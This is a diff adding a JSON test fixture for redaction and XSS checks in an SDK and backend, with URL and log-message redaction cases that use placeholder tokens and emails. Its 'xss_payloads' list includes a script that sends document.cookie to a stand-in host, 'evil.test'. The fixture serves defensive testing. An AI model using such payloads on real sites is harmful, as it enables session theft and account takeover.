@@ -1,0 +1,32 @@
+{
+  "description": "Shared SDK and backend redaction & XSS test cases",
+  "url_redaction": [
+    {
+      "input": "https://app.example.com/checkout?token=secret123&coupon=SAVE10#card-section",
+      "expected": "https://app.example.com/checkout"
+    },
+    {
+      "input": "/reset-password?code=abc999#step2",
+      "expected": "/reset-password"
+    },
+    {
+      "input": "/users/alice@example.com/orders",
+      "expected": "/users/[EMAIL_REDACTED]/orders"
+    }
+  ],
+  "message_redaction": [
+    {
+      "input": "Request failed with Authorization: Bearer eyJhbGciOiJIUzI1NiJ9.payload.sig",
+      "must_not_contain": ["eyJhbGciOiJIUzI1NiJ9", "payload.sig"]
+    },
+    {
+      "input": "User alice@example.com failed validation for password=superSecret",
+      "must_not_contain": ["alice@example.com", "superSecret"]
+    }
+  ],
+  "xss_payloads": [
+    "<img src=x onerror=alert(1)>",
+    "<script>fetch('https://evil.test/?c='+document.cookie)</script>",
+    "javascript:alert(1)"
+  ]
+}
